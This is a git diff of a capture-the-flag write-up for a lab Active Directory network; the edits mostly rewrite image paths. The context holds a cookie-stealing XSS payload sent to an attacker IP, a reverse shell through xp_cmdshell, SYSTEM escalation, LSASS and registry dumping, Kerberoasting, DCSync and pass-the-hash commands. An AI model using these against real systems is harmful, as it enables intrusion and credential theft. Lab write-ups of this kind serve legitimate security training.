@@ -2,7 +2,7 @@
 title: "HackSmarter BITSTREAM Writeup"
 date: 2026-12-08
 categories: [hacksmarter]
-tags: [writeup, active-directory, xss, kerberoast, dcsync]
+tags: [writeup, ad]
 ---
 
 // writeup
@@ -19,7 +19,7 @@ Add `web.bitstream.hsm` to `/etc/hosts` before starting.
 
 nmap reveals ports 22 (SSH) and 80 (HTTP).
 
-![nmap scan results](Pasted%20image%2020261114184257.png)
+![nmap scan results](/assets/img/bitstream/Pasted image 20261114184257.png)
 
 ### Blind XSS → Session Hijack
 
@@ -35,7 +35,7 @@ Then steal the session cookie:
 <body onload="new Image().src='http://192.168.211.2?c='+document['cookie'];">
 ```
 
-![XSS cookie capture](Pasted%20image%2020261114193737.png)
+![XSS cookie capture](/assets/img/bitstream/Pasted image 20261114193737.png)
 
 Set the captured value as `session_id` in the browser via DevTools → Application → Storage → Cookies.
 
@@ -43,7 +43,7 @@ Set the captured value as `session_id` in the browser via DevTools → Applicati
 
 Browsing the portal reveals emails and a user list. The internal messaging endpoint doesn't validate object ownership — iterating message IDs exposes other users' messages.
 
-![IDOR message enumeration](Pasted%20image%2020261114194749.png)
+![IDOR message enumeration](/assets/img/bitstream/Pasted image 20261114194749.png)
 
 This leaks the MSSQL service account credentials: `sql_svc:SQL_Svc_P@ss_99!`
 
@@ -55,9 +55,9 @@ This leaks the MSSQL service account credentials: `sql_svc:SQL_Svc_P@ss_99!`
 
 nmap scan of 10.0.1.7 reveals MSSQL open.
 
-![subnet 2 nmap](Pasted%20image%2020261115174833.png)
+![subnet 2 nmap](/assets/img/bitstream/Pasted image 20261115174833.png)
 
-![mssql port detail](Pasted%20image%2020261115180126.png)
+![mssql port detail](/assets/img/bitstream/Pasted image 20261115180126.png)
 
 > Tried Responder + ntlmrelayx to relay credentials — dead end. Connected directly instead.
 
@@ -67,7 +67,7 @@ nmap scan of 10.0.1.7 reveals MSSQL open.
 impacket-mssqlclient sql_svc:'SQL_Svc_P@ss_99!'@10.0.1.7
 ```
 
-![mssqlclient connected](Pasted%20image%2020261115181838.png)
+![mssqlclient connected](/assets/img/bitstream/Pasted image 20261115181838.png)
 
 Enable `xp_cmdshell`:
 
@@ -79,7 +79,7 @@ xp_cmdshell 'whoami';
 
 Execute a PowerShell base64 reverse shell from [revshells.com](https://revshells.com) (PowerShell #3 Base64) via `xp_cmdshell` to get an initial shell.
 
-![reverse shell caught](Pasted%20image%2020261115184348.png)
+![reverse shell caught](/assets/img/bitstream/Pasted image 20261115184348.png)
 
 Upgrade to a Meterpreter session using msfvenom + multi/handler:
 
@@ -95,7 +95,7 @@ set LPORT 4444
 run
 ```
 
-![meterpreter session](Pasted%20image%2020261115184832.png)
+![meterpreter session](/assets/img/bitstream/Pasted image 20261115184832.png)
 
 ---
 
@@ -103,23 +103,23 @@ run
 
 The service account has `SeImpersonatePrivilege`. Use GodPotato to escalate to SYSTEM.
 
-![SeImpersonatePrivilege](Pasted%20image%2020261115185226.png)
+![SeImpersonatePrivilege](/assets/img/bitstream/Pasted image 20261115185226.png)
 
-![godpotato upload](Pasted%20image%2020261115190616.png)
+![godpotato upload](/assets/img/bitstream/Pasted image 20261115190616.png)
 
-![godpotato execution](Pasted%20image%2020261115190647.png)
+![godpotato execution](/assets/img/bitstream/Pasted image 20261115190647.png)
 
-![SYSTEM shell confirmed](Pasted%20image%2020261115190839.png)
+![SYSTEM shell confirmed](/assets/img/bitstream/Pasted image 20261115190839.png)
 
 Set up a second listener to catch the SYSTEM shell, generate another payload with msfvenom, and execute it through GodPotato:
 
-![msfvenom payload](Pasted%20image%2020261115191353.png)
+![msfvenom payload](/assets/img/bitstream/Pasted image 20261115191353.png)
 
-![payload upload](Pasted%20image%2020261115191425.png)
+![payload upload](/assets/img/bitstream/Pasted image 20261115191425.png)
 
-![payload execute](Pasted%20image%2020261115191532.png)
+![payload execute](/assets/img/bitstream/Pasted image 20261115191532.png)
 
-![SYSTEM meterpreter](Pasted%20image%2020261115191546.png)
+![SYSTEM meterpreter](/assets/img/bitstream/Pasted image 20261115191546.png)
 
 ---
 
@@ -131,7 +131,7 @@ From SYSTEM, dump LSASS and extract credentials with Pypykatz:
 pypykatz lsa minidump lsass.dmp
 ```
 
-![lsass dump](Pasted%20image%2020261115191844.png)
+![lsass dump](/assets/img/bitstream/Pasted image 20261115191844.png)
 
 Cracking the admin hash for WinRM failed. Instead, dump registry hives:
 
@@ -139,13 +139,13 @@ Cracking the admin hash for WinRM failed. Instead, dump registry hives:
 impacket-secretsdump -security SECURITY
 ```
 
-![secretsdump attempt](Pasted%20image%2020261115193136.png)
+![secretsdump attempt](/assets/img/bitstream/Pasted image 20261115193136.png)
 
-![secretsdump output](Pasted%20image%2020261115193402.png)
+![secretsdump output](/assets/img/bitstream/Pasted image 20261115193402.png)
 
-![secrets detail](Pasted%20image%2020261115193449.png)
+![secrets detail](/assets/img/bitstream/Pasted image 20261115193449.png)
 
-![secrets detail 2](Pasted%20image%2020261115193504.png)
+![secrets detail 2](/assets/img/bitstream/Pasted image 20261115193504.png)
 
 Save the registry hives on the target:
 
@@ -154,25 +154,25 @@ REG SAVE HKLM\SYSTEM C:\Windows\Temp\SYSTEM
 REG SAVE HKLM\SECURITY C:\Windows\Temp\SECURITY
 ```
 
-![reg save](Pasted%20image%2020261115193601.png)
+![reg save](/assets/img/bitstream/Pasted image 20261115193601.png)
 
-![reg save output](Pasted%20image%2020261115193607.png)
+![reg save output](/assets/img/bitstream/Pasted image 20261115193607.png)
 
 Download the files and parse locally:
 
-![file download](Pasted%20image%2020261115193659.png)
+![file download](/assets/img/bitstream/Pasted image 20261115193659.png)
 
-![secretsdump parse](Pasted%20image%2020261115193813.png)
+![secretsdump parse](/assets/img/bitstream/Pasted image 20261115193813.png)
 
 Got a hash for `bob`. Crack it:
 
-![hash identified](Pasted%20image%2020261115194111.png)
+![hash identified](/assets/img/bitstream/Pasted image 20261115194111.png)
 
 ```bash
 hashcat -m 2100 bob.hash /usr/share/wordlists/rockyou.txt
 ```
 
-![hashcat result](Pasted%20image%2020261115194421.png)
+![hashcat result](/assets/img/bitstream/Pasted image 20261115194421.png)
 
 **`bob:pokemon`**
 
@@ -182,15 +182,15 @@ hashcat -m 2100 bob.hash /usr/share/wordlists/rockyou.txt
 
 Confirm `bob` is a domain user via SMB against the workstation (10.0.1.6):
 
-![smb auth check](Pasted%20image%2020261201180800.png)
+![smb auth check](/assets/img/bitstream/Pasted image 20261201180800.png)
 
 Run SharpHound and import into BloodHound (default creds `neo4j:neo4j`):
 
-![bloodhound import](Pasted%20image%2020261201183434.png)
+![bloodhound import](/assets/img/bitstream/Pasted image 20261201183434.png)
 
 BloodHound identifies a Kerberoastable account:
 
-![kerberoastable user](Pasted%20image%2020261201185548.png)
+![kerberoastable user](/assets/img/bitstream/Pasted image 20261201185548.png)
 
 Direct Kerberoasting fails because the DC (10.0.2.5) is in a separate subnet we can't reach. Set up Ligolo-ng to tunnel through the MSSQL server:
 
@@ -202,9 +202,9 @@ Direct Kerberoasting fails because the DC (10.0.2.5) is in a separate subnet we 
 agent.exe -connect <tun0>:11601 -ignore-cert
 ```
 
-![ligolo agent running](Pasted%20image%2020261204184040.png)
+![ligolo agent running](/assets/img/bitstream/Pasted image 20261204184040.png)
 
-![ligolo tunnel up](Pasted%20image%2020261204184051.png)
+![ligolo tunnel up](/assets/img/bitstream/Pasted image 20261204184051.png)
 
 Kerberoast through the tunnel:
 
@@ -212,9 +212,9 @@ Kerberoast through the tunnel:
 impacket-GetUserSPNs bitstream.hsm/bob:pokemon -dc-ip 10.0.2.5 -request -outputfile hash.txt
 ```
 
-![getuserSPNs output](Pasted%20image%2020261204184253.png)
+![getuserSPNs output](/assets/img/bitstream/Pasted image 20261204184253.png)
 
-![ticket captured](Pasted%20image%2020261204184321.png)
+![ticket captured](/assets/img/bitstream/Pasted image 20261204184321.png)
 
 ```bash
 hashcat -m 13100 hash.txt /usr/share/wordlists/rockyou.txt
@@ -231,13 +231,13 @@ nxc smb 10.0.1.6 -u "eddie" -p "superman"
 nxc rdp 10.0.1.6 -u "eddie" -p "superman"
 ```
 
-![nxc rdp auth](Pasted%20image%2020261204184737.png)
+![nxc rdp auth](/assets/img/bitstream/Pasted image 20261204184737.png)
 
 ```bash
 xfreerdp /u:eddie /p:superman /v:10.0.1.6
 ```
 
-![RDP session](Pasted%20image%2020261204184817.png)
+![RDP session](/assets/img/bitstream/Pasted image 20261204184817.png)
 
 Enumerate saved credentials:
 
@@ -245,15 +245,15 @@ Enumerate saved credentials:
 cmdkey /list
 ```
 
-![cmdkey output](Pasted%20image%2020261204185005.png)
+![cmdkey output](/assets/img/bitstream/Pasted image 20261204185005.png)
 
-![credential manager](Pasted%20image%2020261204185831.png)
+![credential manager](/assets/img/bitstream/Pasted image 20261204185831.png)
 
 BloodHound shows the user recovered from saved credentials has **GenericAll** over another account — a misconfiguration, not a CVE.
 
-![bloodhound ACL path](Pasted%20image%2020261204192957.png)
+![bloodhound ACL path](/assets/img/bitstream/Pasted image 20261204192957.png)
 
-![genericall detail](Pasted%20image%2020261204195817.png)
+![genericall detail](/assets/img/bitstream/Pasted image 20261204195817.png)
 
 ---
 
@@ -261,22 +261,22 @@ BloodHound shows the user recovered from saved credentials has **GenericAll** ov
 
 Force a password reset on the target account via rpcclient:
 
-![rpcclient](Pasted%20image%2020261208182441.png)
+![rpcclient](/assets/img/bitstream/Pasted image 20261208182441.png)
 
 ```bash
 rpcclient -U "bitstream.hsm/<controlled_user>%<password>" 10.0.2.5
 rpcclient $> setuserinfo2 James 23 'Newpass123!'
 ```
 
-![setuserinfo2](Pasted%20image%2020261208182552.png)
+![setuserinfo2](/assets/img/bitstream/Pasted image 20261208182552.png)
 
-![password reset confirmed](Pasted%20image%2020261208182737.png)
+![password reset confirmed](/assets/img/bitstream/Pasted image 20261208182737.png)
 
-![smb access](Pasted%20image%2020261208182820.png)
+![smb access](/assets/img/bitstream/Pasted image 20261208182820.png)
 
-![file share contents](Pasted%20image%2020261208182945.png)
+![file share contents](/assets/img/bitstream/Pasted image 20261208182945.png)
 
-![backup script](Pasted%20image%2020261208183117.png)
+![backup script](/assets/img/bitstream/Pasted image 20261208183117.png)
 
 No RDP access for James. Connect via smbclient to browse the share:
 
@@ -284,7 +284,7 @@ No RDP access for James. Connect via smbclient to browse the share:
 impacket-smbclient <user>:'<password>'@10.0.2.5
 ```
 
-![smbclient session](Pasted%20image%2020261208183144.png)
+![smbclient session](/assets/img/bitstream/Pasted image 20261208183144.png)
 
 A backup script on the share contains plaintext credentials for a service account with replication rights.
 
@@ -298,7 +298,7 @@ The service account has DS-Replication rights. Run secretsdump to perform DCSync
 impacket-secretsdump bitstream.hsm/<svc_account>:'<password>'@10.0.2.5
 ```
 
-![secretsdump dcsync](Pasted%20image%2020261208183556.png)
+![secretsdump dcsync](/assets/img/bitstream/Pasted image 20261208183556.png)
 
 Pass the Administrator hash:
 
@@ -306,14 +306,14 @@ Pass the Administrator hash:
 nxc winrm 10.0.2.5 -u administrator -H '<NTLM_hash>'
 ```
 
-![nxc winrm PTH](Pasted%20image%2020261208183741.png)
+![nxc winrm PTH](/assets/img/bitstream/Pasted image 20261208183741.png)
 
 ```bash
 evil-winrm -i 10.0.2.5 -u administrator -H '<NTLM_hash>'
 ```
 
-![evil-winrm admin shell](Pasted%20image%2020261208183822.png)
+![evil-winrm admin shell](/assets/img/bitstream/Pasted image 20261208183822.png)
 
-![root flag](Pasted%20image%2020261208183831.png)
+![root flag](/assets/img/bitstream/Pasted image 20261208183831.png)
 
 Room done.
